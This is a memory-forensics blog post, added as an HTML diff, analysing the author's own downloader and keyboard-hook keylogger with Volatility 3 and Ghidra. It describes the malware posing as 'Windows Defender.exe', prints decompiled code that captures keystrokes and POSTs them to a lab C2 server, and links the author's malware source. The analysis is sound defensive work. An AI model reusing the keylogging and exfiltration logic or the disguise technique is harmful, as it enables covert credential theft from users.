@@ -1,0 +1,331 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <script>(function(){var d=document.documentElement,t=null;d.className+=' js';try{t=localStorage.getItem('deceptiverat-theme')}catch(e){}if(t!=='light'&&t!=='dark'){t=(window.matchMedia&&window.matchMedia('(prefers-color-scheme: light)').matches)?'light':'dark'}d.setAttribute('data-theme',t)})();</script>
+  <title>Analyzing my own downloader and keylogger in memory — DeceptiveRat</title>
+  <meta name="description" content="Volatility 3 and Ghidra triage of a keyboard-hook keylogger, confirmed through multiple execution artifacts." />
+  <link rel="canonical" href="https://deceptiverat.github.io/writing/keylogger-memory-triage.html" />
+  <link rel="alternate" hreflang="en" href="https://deceptiverat.github.io/writing/keylogger-memory-triage.html" />
+  <link rel="alternate" hreflang="ko" href="https://deceptiverat.github.io/ko/writing/keylogger-memory-triage.html" />
+  <link rel="alternate" hreflang="x-default" href="https://deceptiverat.github.io/writing/keylogger-memory-triage.html" />
+  <meta property="og:url" content="https://deceptiverat.github.io/writing/keylogger-memory-triage.html" />
+  <meta property="og:title" content="Analyzing my own downloader and keylogger in memory — DeceptiveRat" />
+  <meta property="og:description" content="Volatility 3 and Ghidra triage of a keyboard-hook keylogger, confirmed through multiple execution artifacts." />
+  <meta property="og:type" content="article" />
+  <meta property="og:image" content="https://deceptiverat.github.io/og.png" />
+  <meta property="og:image:width" content="1200" />
+  <meta property="og:image:height" content="630" />
+  <meta property="og:locale" content="en_US" />
+  <meta property="og:locale:alternate" content="ko_KR" />
+  <meta property="og:site_name" content="DeceptiveRat" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <link rel="icon" type="image/svg+xml" href="../favicon.svg" />
+  <link rel="stylesheet" href="../style.css" />
+  <script src="../site.js" defer></script>
+</head>
+<body>
+  <div class="layout">
+    <aside class="sidebar" aria-label="WRITING">
+      <div class="sidebar-top">
+        <div class="handle-row">
+          <a href="../index.html" class="handle">← deceptiverat.github.io</a>
+          <div class="handle-actions">
+            <a class="icon-btn lang-switch" data-lang-switch href="../ko/writing/keylogger-memory-triage.html" hreflang="ko" lang="ko" aria-label="Read this page in Korean">한국어</a>
+            <button id="theme-toggle" class="icon-btn js-only" type="button" aria-label="Toggle color theme"><span class="when-dark">LIGHT</span><span class="when-light">DARK</span></button>
+          </div>
+        </div>
+        <p class="side-section-label">WRITING</p>
+        <nav class="side-nav" aria-label="WRITING">
+          <a href="notepad-memory.html" class="nav-link"><span class="nav-idx">01</span> Recovering unsaved Notepad text from Windows memory</a>
+          <a href="notepad-undo-history.html" class="nav-link"><span class="nav-idx">02</span> Recovering Notepad&#x27;s Ctrl+Z undo history</a>
+          <a href="kakaotalk-credentials-memory.html" class="nav-link"><span class="nav-idx">03</span> Recovering KakaoTalk PC login credentials from memory</a>
+          <a href="keylogger-memory-triage.html" class="nav-link active"><span class="nav-idx">04</span> Analyzing my own downloader and keylogger in memory</a>
+          <a href="fat32-manual-recovery.html" class="nav-link"><span class="nav-idx">05</span> Recovering deleted files from FAT32 by hand</a>
+          <a href="digital-evidence-acquisition.html" class="nav-link"><span class="nav-idx">06</span> Acquiring digital evidence (in Korean)</a>
+        </nav>
+      </div>
+      <div class="sidebar-bottom">
+        <div class="contact-links">
+          <a href="../index.html#writing" class="action-btn">← All Writing</a>
+          <a href="https://github.com/DeceptiveRat" target="_blank" rel="noopener noreferrer" class="action-btn primary">github/DeceptiveRat ↗</a>
+          <a href="https://www.linkedin.com/in/%EC%8A%B9%EC%88%98-%EA%B9%80-8833362b3/" target="_blank" rel="noopener noreferrer" class="action-btn">LinkedIn ↗</a>
+          <button id="copy-email" type="button" class="action-btn js-only" data-u="0101087ssk" data-d="gmail.com" data-copied="copied to clipboard">Copy Email</button>
+        </div>
+      </div>
+    </aside>
+
+    <main class="content">
+      <article class="detail-article">
+        <header class="detail-header">
+          <div class="detail-top-row"><span class="section-code">MEMORY FORENSICS</span><span class="post-lang">EN</span></div>
+          <h1 class="detail-title">Analyzing my own downloader and keylogger in memory</h1>
+          <p class="detail-subtitle">Volatility 3 and Ghidra triage of a keyboard-hook keylogger, confirmed through multiple execution artifacts.</p>
+        </header>
+        <div class="detail-links post-links">
+          <a href="https://github.com/DeceptiveRat/Study_Blog/blob/main/Memory%20Forensics/Post%201%20-%20downloader%20and%20keylogger.md" target="_blank" rel="noopener noreferrer" class="action-btn primary detail-link-btn original-link">Original on GitHub ↗</a>
+          <span class="footer-note">Written in English</span>
+        </div>
+        <div class="prose" lang="en">
+<h2>1. Scenario</h2>
+<p>User executed an exe file they found on the Internet.</p>
+<p>The exe file, named <em>malware_downloader.exe</em>, works as follows:</p>
+<ol>
+<li>create connection to C2 server at 192.168.56.1:8081</li>
+<li>send an HTTP get request for <em>CATT.jpg</em> to the C2 server</li>
+<li>write data in <em>CATT.jpg</em> at offset <code>0x1ffe</code> as <em>userdata.zip</em></li>
+<li>unzip <em>userdata.zip</em> to <em>keylogger.exe</em></li>
+<li>copy <em>keylogger.exe</em> to <code>C:\Users\Public\Windows Defender.exe</code></li>
+<li>delete <em>userdata.zip</em> and <em>keylogger.exe</em></li>
+<li>run <code>C:\Users\Public\Windows Defender.exe</code></li>
+</ol>
+<p>The new exe file, <em>Windows Defender.exe</em>, works as follows:</p>
+<ol>
+<li>delete <em>malware_downloader.exe</em></li>
+<li>install hook to monitor keyboard input</li>
+<li>start thread that sends captured keyboard input to C2 server at 192.168.56.1:8080</li>
+</ol>
+<p>The memory dump was created with:</p>
+<pre><code class="language-sh">$ VBoxManage list vms
+[REMOVED]
+&quot;Malware Analysis Workstation&quot; {ID}
+[REMOVED]
+$ VBoxManage debugvm {ID} dumpvmcore --filename keylogger_captured.raw
+</code></pre>
+<h2>2. analyzing memory dump</h2>
+<h3>2.1. viewing active processes</h3>
+<p>First, I checked pslist:</p>
+<pre><code class="language-sh">$ vol -r pretty -f keylogger_captured.raw windows.pslist &gt; pslist.txt
+$ cat pslist.txt
+[REMOVED]
+</code></pre>
+<p>Upon first glance, nothing looked suspicious.</p>
+<h3>2.2. viewing process tree</h3>
+<p>Next I checked the process tree:</p>
+<pre><code class="language-sh">$ vol -f keylogger_captured.raw -r pretty windows.pstree &gt; pstree.txt
+$ cat pstree.txt
+[REMOVED]
+		|  PID | PPID |  ImageFileName |      Offset(V) | Threads | Handles | SessionId | Wow64 |                     CreateTime |
+[REMOVED]
+*       | 5740 | 3896 | Windows Defend | 0xac87b0ef5080 |       9 |       - |         1 | False | 2026-04-08 06:06:16.000000 UTC |
+[REMOVED]
+</code></pre>
+<p>PID 5740 parent process didn't exist anymore, which was suspicious.</p>
+<pre><code class="language-sh">$ vol -f keylogger_captured.raw -r pretty windows.pstree --pid 5740
+Volatility 3 Framework 2.27.0
+   |  PID | PPID |  ImageFileName |      Offset(V) | Threads | Handles | SessionId | Wow64 |                     CreateTime | ExitTime |                                                     Audit |                                                                                     Cmd |                                 Path
+*  | 5740 | 3896 | Windows Defend | 0xac87b0ef5080 |       9 |       - |         1 | False | 2026-04-08 06:06:16.000000 UTC |      N/A | \Device\HarddiskVolume2\Users\Public\Windows Defender.exe | &quot;C:\Users\Public\Windows Defender.exe&quot; &quot;C:\Users\User\Downloads\malware_downloader.exe&quot; | C:\Users\Public\Windows Defender.exe
+** | 4712 | 5740 |    conhost.exe | 0xac87abc650c0 |       4 |       - |         1 | False | 2026-04-08 06:06:16.000000 UTC |      N/A |      \Device\HarddiskVolume2\Windows\System32\conhost.exe |                                                 \??\C:\Windows\system32\conhost.exe 0x4 |      C:\Windows\system32\conhost.exe
+</code></pre>
+<p>Upon further analysis, there are 2 things that catch my eye. First, the command line argument shows a suspicious exe file in the download directory. Next, the image is under <code>C:\Users\Public</code> which is strange for <em>Windows Defender</em>.</p>
+<h3>2.3. disassembling PID 5740</h3>
+<pre><code class="language-sh">$ vol -f keylogger_captured.raw windows.pslist --dump --pid 5740
+Volatility 3 Framework 2.27.0
+Progress:  100.00               PDB scanning finished
+PID     PPID    ImageFileName   Offset(V)       Threads Handles SessionId       Wow64   CreateTime      ExitTime        File output
+5740    3896    Windows Defend  0xac87b0ef5080  9       -       1       False   2026-04-08 06:06:16.000000 UTC  N/A     5740.Windows Defend.0x7ff7b1310000.dmp
+$ file 5740.Windows\ Defend.0x7ff7b1310000.dmp
+5740.Windows Defend.0x7ff7b1310000.dmp: PE32+ executable (console) x86-64, for MS Windows, 19 sections
+</code></pre>
+<p><img src="keylogger-memory-triage/imported_functions_1.png" alt="imported_functions_1" /><br />
+<img src="keylogger-memory-triage/imported_functions_2.png" alt="imported_functions_2" /></p>
+<p>Upon dumping and the executable and viewing imported functions, several interesting functions can be seen. The executable seems to 1) create threads, 2) create hooks, and 3) connect to a remote server.</p>
+<p>First, let's check references to WININET functions:</p>
+<pre><code class="language-C">undefined8 FUN_7ff7b1311761(void)
+{
+[REMOVED]
+  local_20 = InternetOpenA(&quot;keylogger&quot;,1,0,0,in_stack_fffffffffffffd08 &amp; 0xffffffff00000000);
+[REMOVED]
+    local_28 = InternetConnectA(local_20,&quot;192.168.56.1&quot;,0x1f90,0,0,CONCAT44(uVar5,3),0,0);
+[REMOVED]
+      local_30 = HttpOpenRequestA(local_28,&amp;DAT_7ff7b131a02b,&quot;/logs/&quot;,0,0,0,0,0);
+[REMOVED]
+        FUN_7ff7b1317fb0(local_2a8,(uint **)&quot;{\&quot;content\&quot;: \&quot;STARTOFKEYS_%s_ENDOFKEYS\&quot;}&quot;,
+                         (uint *)s_NOTEPAD[13][160][160][160][160][_7ff7b131d040,uVar2);
+						builtin_strncpy(local_2d8,&quot;Content-Type: application/json\r\n&quot;,0x21);
+[REMOVED]
+						iVar1 = HttpSendRequestA(local_30,local_2d8,sVar4 &amp; 0xffffffff,local_2a8,sVar3 &amp; 0xffffffff)
+[REMOVED]
+</code></pre>
+<p>Function at VA <code>0x7ff7b1311761</code> is the only function to reference <code>WININET</code> functions. It seems to establish a connection with the C2 server and send data an HTTP request.</p>
+<p>The C2 server is at IP 192.168.56.1 and port 8080(<code>0x1f90</code>)</p>
+<p>The HTTP request has <code>local_2d8</code> as the request header and <code>local_2a8</code> as the optional data. You can see the content of <code>local_2d8</code> from the <code>strncpy</code> function. <code>local_2a8</code> however, is not as straightforward. It is unclear what <code>FUN_7ff7b1317fb0</code> does, but from the format, it seems to be a function similar to <code>sprintf</code>, where the first argument is the buffer and the of the string follows.</p>
+<p>Assuming this hypothesis is correct, let's view what's inside <code>local_2a8</code>.</p>
+<p><img src="keylogger-memory-triage/5740_VA_7ff7b131d040.png" alt="5740_VA_7ff7b131d040" /></p>
+<pre><code class="language-hex">4e 4f 54 45 50 41 44 5b 31 33 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 50 41 53 53 57 4f 52 44 5b 31 36 30 5d 5b 31 38 36 5d 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+</code></pre>
+<p>This is the data at VA <code>0x7ff7b131d040</code>. We can decode this using <em>Cyberchef</em>.</p>
+<pre><code class="language-text">NOTEPAD[13][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160]PASSWORD[160][186]
+</code></pre>
+<p>We can assume <code>local_2a8</code> is as follows:</p>
+<pre><code class="language-text">{&quot;content&quot;: &quot;STARTOFKEYS_NOTEPAD[13][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160]PASSWORD[160][186]_ENDOFKEYS&quot;}
+</code></pre>
+<p>Now that we know what data is sent to the C2 server, time to see how it is collected. The data in <code>local_2a8</code> suggests keyboard input is being captured and exfiltrated. If this is true, <code>SetWindowsHookExA</code> should create a hook for keyboard input.</p>
+<p><img src="keylogger-memory-triage/5740_SetWindowsHookExA_references.png" alt="5740_SetWindowsHookExA_references" /></p>
+<p>There is only 1 reference to <code>SetWindowsHookExA</code>, at <code>0x7ff7b131168b</code>. Following this address, we can see:</p>
+<pre><code class="language-C">undefined8 FUN_7ff7b131161a(undefined8 param_1,longlong param_2)
+[REMOVED]
+  Sleep(1000);
+  remove(*(char **)(param_2 + 8));
+  memset(s_NOTEPAD[13][160][160][160][160][_7ff7b131d040,0,500);
+  local_10 = SetWindowsHookExA(0xd,(HOOKPROC)&amp;LAB_7ff7b1311480,(HINSTANCE)0x0,0);
+  if (local_10 == (HHOOK)0x0) {
+    uVar1 = 0xffffffff;
+  }
+  else {
+    InitializeCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
+    CreateThread((LPSECURITY_ATTRIBUTES)0x0,0,(LPTHREAD_START_ROUTINE)&amp;LAB_7ff7b13115a1,(LPVOID)0x0,
+                 0,(LPDWORD)0x0);
+    while( true ) {
+      local_14 = GetMessageW(&amp;local_48,(HWND)0x0,0,0);
+      if (local_14 == 0) break;
+      TranslateMessage(&amp;local_48);
+      DispatchMessageW(&amp;local_48);
+    }
+    DeleteCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
+    UnhookWindowsHookEx(local_10);
+    uVar1 = 0;
+  }
+  return uVar1;
+}
+</code></pre>
+<p>There are several interesting things we can find out from this function.</p>
+<p>The <code>remove</code> function imported from <em>msvcrt.dll</em> is used to delete a file<sup>[1]</sup>. This means <code>param_2 + 8</code> is a pointer to the filename being deleted. We know that a suspicious exe file was passed as the second command line argument to PID 5740 when it started execution. Because each pointer is 8 bytes long, <code>param_2 + 8</code> would point to the second element in the <code>char*</code> array. Thus we can conclude this function is the main function, and that <code>C:\Users\User\Downloads\malware_downloader.exe</code> is the parent that spawned PID 5740.</p>
+<p>A thread that starts at <code>LAB_7ff7b13115a1</code> is created. A quick look at that address shows it calls <code>FUN_7ff7b1311761</code> which is the function that connects and sends data to the C2 server.</p>
+<p>The message functions are there because Windows requires a message loop to process low-level hooks<sup>[4]</sup>.</p>
+<p><code>0xd</code> is 13 in decimal, which means <code>SetWindowsHookExA</code> sets a hook on <code>WH_KEYBOARD_LL</code><sup>[2]</sup>. This confirms our suspicion that keyboard input is being captured.</p>
+<p>At <code>0x7ff7b1311480</code> we should be able to find the hook procedure.</p>
+<pre><code class="language-C">void UndefinedFunction_7ff7b1311480(int param_1,WPARAM param_2,byte *param_3,undefined8 param_4)
+{
+  FILE aFStack_208 [10];
+  byte bStack_9;
+
+  if ((param_1 == 0) &amp;&amp; (param_2 == 0x100)) {
+    bStack_9 = *param_3;
+    if (((bStack_9 &lt; 0x41) || (0x5a &lt; bStack_9)) &amp;&amp; ((bStack_9 &lt; 0x30 || (0x39 &lt; bStack_9)))) {
+      FUN_7ff7b1317fb0(aFStack_208,(uint **)&quot;[%ld]&quot;,(uint *)(ulonglong)bStack_9,param_4);
+    }
+    else {
+      FUN_7ff7b1317fb0(aFStack_208,(uint **)&amp;DAT_7ff7b131a006,(uint *)(ulonglong)bStack_9,param_4);
+    }
+    EnterCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
+    strcat(s_NOTEPAD[13][160][160][160][160][_7ff7b131d040,(char *)aFStack_208);
+    LeaveCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
+  }
+  CallNextHookEx((HHOOK)0x0,param_1,param_2,(LPARAM)param_3);
+  return;
+}
+</code></pre>
+<p>Because this function is a hook procedure, we can tell what each argument is<sup>[3]</sup>. <code>param_4</code> seems to be an error created while disassembling.</p>
+<p>We already concluded <code>FUN_7ff7b1317fb0</code> is a function like <code>sprintf</code>. This means <code>aFStack_208</code> contains some integer surrounded by brackets or <code>DAT_7ff7b131a006</code>. A quick check shows <code>DAT_7ff7b131a006</code> contains &quot;%c&quot;. So <code>aFStack_208</code> contains either an integer or a character. From the string at <code>0x7ff7b131d040</code>, we can infer <code>aFStack_208</code> contains an integer if it is not an ascii character or an ascii character. <code>0x41</code>, <code>0x5a</code>, <code>0x30</code>, and <code>0x39</code> correspond to &quot;A&quot;, &quot;Z&quot;, &quot;0&quot;, and &quot;9&quot;, further supporting our theory.</p>
+<p>The rest of the code concatenates <code>aFStack_208</code>, which is the key that was pressed, to <code>0x7ff7b131d040</code> to save it and then calls <code>CallNextHookEx</code> so the key input is passed along as if nothing happened.</p>
+<p>As a result of disassembling the executable, we now know a lot more than we did previously:</p>
+<ol>
+<li>PID 5740 records keyboard input and sends it to a C2 server at 192.168.56.1:8080</li>
+<li><code>C:\Users\User\Downloads\malware_downloader.exe</code> is the parent process and has been deleted by PID 5740</li>
+</ol>
+<h3>2.4. open connections</h3>
+<p>We can verify what we found out from disassembling the executable. First let's check open connections:</p>
+<pre><code class="language-sh">$ vol -r csv -f keylogger_captured.raw windows.netscan &gt; netscan.csv
+$ csvtool readable netscan.csv | grep -e &quot;5740&quot; -e &quot;TreeDepth&quot;
+TreeDepth Offset         Proto LocalAddr                 LocalPort ForeignAddr  ForeignPort State       PID  Owner          Created
+0         0xac87a8f0f010 TCPv4 192.168.56.5              49673     192.168.56.1 8080        ESTABLISHED 5740 Windows Defend 2026-04-08 06:06:27.000000 UTC
+</code></pre>
+<p>This confirms the C2 IP and port.</p>
+<h3>2.5. threads</h3>
+<p>PID 5740 should have a thread that starts at <code>0x7ff7b13115a1</code>. If we try the <em>windows.threads</em> plugin:</p>
+<pre><code class="language-sh">$ vol -f keylogger_captured.raw -r csv windows.threads &gt; threads.csv
+$ csvtool readable threads.csv | grep -e &quot;5740&quot; -e &quot;TID&quot;
+TreeDepth Offset         PID  TID  StartAddress   StartPath                      Win32StartAddress Win32StartPath                                                                                                        CreateTime                     ExitTime
+0         0xac87b083b080 5740 5956 0x7ffe24bdcc70 \\Windows\\System32\\ntdll.dll 0x7ff7b1311410    \\Users\\Public\\Windows Defender.exe                                                                                 2026-04-08 06:06:16.000000 UTC 1600-09-16 18:39:40.000000 UTC
+[REMOVED]
+0         0xac87b0fe34c0 5740 3760 0xe584daa4c620 -                              0x7ff7b13115a1    \\Users\\Public\\Windows Defender.exe                                                                                 2026-04-08 06:06:17.000000 UTC 1600-09-16 18:39:41.000000 UTC
+[REMOVED]
+</code></pre>
+<p>The first thread starts at <code>0x7ff7b1311410</code> which should be the address of the entry point. You can confirm this by looking at the <code>AddressOfEntryPoint</code> member of the <code>_IMAGE_OPTIONAL_HEADER64</code></p>
+<p><img src="keylogger-memory-triage/5740_AddressOfEntryPoint.png" alt="5740_AddressOfEntryPoint" /></p>
+<p>The second thread starts at <code>0x7ff7b13115a1</code> which is the address of the function that connects to the C2 server and sends data.</p>
+<h3>2.6. process history</h3>
+<pre><code class="language-sh">$ vol -f keylogger_captured.raw -r csv windows.registry.amcache &gt; amcache.csv
+$ csvtool col 2,3,5,6,7,8,9 amcache.csv | csvtool readable - | grep -F -e &quot;SHA1&quot; -e &quot;Defender&quot; -e &quot;downloader.exe&quot;
+EntryType Path                                                                                                                                                                  LastModifyTime                 LastModifyTime2 InstallTime CompileTime SHA1
+File      c:\\users\\user\\downloads\\malware_downloader.exe                                                                                                                    2026-04-08 06:06:16.000000 UTC N/A             N/A         -           8b7e22e495a292c3e0cc43a9610da91cf0f6b276
+$ vol -f keylogger_captured.raw -r csv windows.shimcachemem &gt; shimcachemem.csv
+$ csvtool readable shimcachemem.csv | grep -F -e TreeDepth -e &quot;downloader.exe&quot; -e &quot;Defender.exe&quot;
+TreeDepth Order Last Modified                  Last Update Exec Flag File Size File Path
+0         2     2026-04-08 06:06:16.000000 UTC N/A         N/A       N/A       C:\\Users\\Public\\Windows Defender.exe
+0         4     2026-04-08 05:31:53.000000 UTC N/A         N/A       N/A       C:\\Users\\User\\Downloads\\malware_downloader.exe
+0         8     2026-04-08 05:31:53.000000 UTC N/A         N/A       N/A       SIGN.MEDIA=4441A88 malware_downloader.exe
+$ vol -f keylogger_captured.raw -r csv windows.registry.userassist &gt; userassist.csv
+$ csvtool col 5,6,7,8,9,10,11,12 userassist.csv | csvtool readable - | grep -e &quot;downloader.exe&quot; -e &quot;Last Write Time&quot;
+Last Write Time                Type  Name                                                                                                          ID  Count Focus Count Time Focused   Last Updated
+2026-04-08 06:06:25.000000 UTC Value C:\\Users\\User\\Downloads\\malware_downloader.exe                                                            N/A 1     0           0:00:00.610000 2026-04-08 06:06:16.000000 UTC
+</code></pre>
+<p>The parent process did exist and was run at <code>2026-04-08 06:06:16.000000 UTC</code>. It only ran once and for a very short time.</p>
+<h3>2.7. memory</h3>
+<p>In <code>_EPROCESS.ImageFileName</code> is a 15 byte array containing the image file name. Because it can only contain 14 bytes of the name (1 byte is reserved for the null terminator), we should be able to find the <code>_EPROCESS</code> structure for <em>malware_downloader.exe</em> if it still exists in memory.</p>
+<pre><code class="language-sh">$ vol -f keylogger_captured.raw yarascan.YaraScan --yara-string &quot;{ 6d 61 6c 77 61 72 65 5f 64 6f 77 6e 6c 6f 00 }&quot; --max-size 4435369676Volatility 3 Framework 2.27.0
+Progress:  100.00               PDB scanning finished
+Offset  Rule    Component       Value
+
+0xe584d5908948  default.r1      $a
+6d 61 6c 77 61 72 65 5f 64 6f 77 6e 6c 6f 00    malware_downlo.
+</code></pre>
+<p>There is exactly 1 match for the file name, which is a good start. Next let's check the <code>_EPROCESS</code> structure using <em>volshell</em>.</p>
+<pre><code class="language-sh">$ volshell -f keylogger_captured.raw -w --pid 5740
+[REMOVED]
+(layer_name_Process5740_3) &gt;&gt;&gt; dt(&quot;_EPROCESS&quot;, 0xe584d59083a0)
+    0x0 :   Pcb                                    symbol_table_name1!_KPROCESS                               offset: 0xac87b0ef5080
+[REMOVED]
+  0x440 :   UniqueProcessId                        *symbol_table_name1!void                                   0x1 (unreadable pointer)
+[REMOVED]
+  0x468 :   CreateTime                             symbol_table_name1!_LARGE_INTEGER                          offset: 0xe584d5908808
+[REMOVED]
+  0x498 :   VirtualSize                            symbol_table_name1!unsigned long long                      435811593840
+[REMOVED]
+  0x520 :   SectionBaseAddress                     *symbol_table_name1!void                                   0x1 (unreadable pointer)
+[REMOVED]
+  0x540 :   InheritedFromUniqueProcessId           *symbol_table_name1!void                                   0x6769666e6f63 (unreadable pointer)
+[REMOVED]
+  0x5a8 :   ImageFileName                          symbol_table_name1!array                                   ['109', '97', '108', '119', '97', '114', '101', '95', '100', '111', '119', '110', '108', '111', '0']
+[REMOVED]
+  0x5c0 :   SeAuditProcessCreationInfo             symbol_table_name1!_SE_AUDIT_PROCESS_CREATION_INFO         offset: 0xe584d5908960
+[REMOVED]
+  0x7d4 :   ExitStatus                             symbol_table_name1!long                                    0
+[REMOVED]
+  0x7d8 :   VadRoot                                symbol_table_name1!_RTL_AVL_TREE                           offset: 0xe584d5908b78
+[REMOVED]
+  0x840 :   ExitTime                               symbol_table_name1!_LARGE_INTEGER                          offset: 0xe584d5908be0
+[REMOVED]
+(layer_name_Process5740_3) &gt;&gt;&gt; db(0xe584d5908808, 8)
+0xe584d5908808    02 00 00 00 00 00 00 00                            ........
+(layer_name_Process5740_3) &gt;&gt;&gt; db(0xe584d5908960)
+0xe584d5908960    03 00 00 00 00 00 00 00 01 00 00 00 00 00 00 00    ................
+0xe584d5908970    0e 00 0f 00 00 00 00 00 80 89 90 d5 84 e5 ff ff    ................
+[REMOVED]
+</code></pre>
+<p>Unfortunately, after terminating, most of the data seems to have been cleaned up. I could not find any useful data from the data structure.</p>
+<h2>3. conclusion</h2>
+<p>Using a simple keylogger and downloader, I created artifacts and analyzed the memory dump using <em>Volatility</em>.</p>
+<p>The keylogger and downloader used in this scenario can be found in the references below.</p>
+<h2>references</h2>
+<p>[1] MicrosoftDocs/cpp-docs/docs/c-runtime-library/reference/remove-wremove.md, 2026/04/08, https://github.com/MicrosoftDocs/cpp-docs/blob/main/docs/c-runtime-library/reference/remove-wremove.md<br />
+[2] SetWindowsHookExA function (winuser.h), 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-setwindowshookexa<br />
+[3] HOOKPROC callback function (winuser.h), 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/api/winuser/nc-winuser-hookproc<br />
+[4] LowLevelKeyboardProc funcion, 2026/04/08, https://learn.microsoft.com/en-us/windows/win32/winmsg/lowlevelkeyboardproc<br />
+[5] (DeceptiveRat, 2025/05/08) DeceptiveRat/malware-dev/windows-simple_keylogger, 2026/04/08, https://github.com/DeceptiveRat/malware-dev/tree/main/windows-simple_keylogger</p>
+
+        </div>
+      </article>
+
+      <nav class="detail-pager" aria-label="WRITING"><a class="pager-link" href="kakaotalk-credentials-memory.html">← Recovering KakaoTalk PC login credentials from memory</a><a class="pager-link" href="fat32-manual-recovery.html">Recovering deleted files from FAT32 by hand →</a></nav>
+
+      <footer class="site-footer">
+        <span>deceptiverat.github.io</span>
+        <span>Static HTML/CSS · Self-hosted fonts · No trackers</span>
+      </footer>
+    </main>
+  </div>
+</body>
+</html>
